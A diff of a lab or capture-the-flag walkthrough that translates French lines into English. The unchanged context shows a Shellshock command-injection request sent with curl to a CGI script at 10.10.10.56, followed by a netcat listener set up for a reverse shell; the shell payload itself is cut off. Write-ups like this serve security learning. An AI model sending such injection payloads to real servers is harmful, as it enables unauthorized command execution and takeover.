@@ -121,7 +121,7 @@ To test command execution, we use **curl** with a malicious User-Agent:
 curl -s -X GET "http://10.10.10.56/cgi-bin/user.sh" -H "User-Agent: () { :; }; echo; /usr/bin/whoami"
 ```
 
-Cela retourne le nom de l'utilisateur actif.
+This returns the active username.
 
 <figure><img src="../../../.gitbook/assets/image (925).png" alt=""><figcaption></figcaption></figure>
 
@@ -135,7 +135,7 @@ To get a reverse shell:
 nc -nlvp 443
 ```
 
-2. Injectez le payload suivant :
+2. Inject the following payload:
 
 {% code overflow="wrap" %}
 ```bash
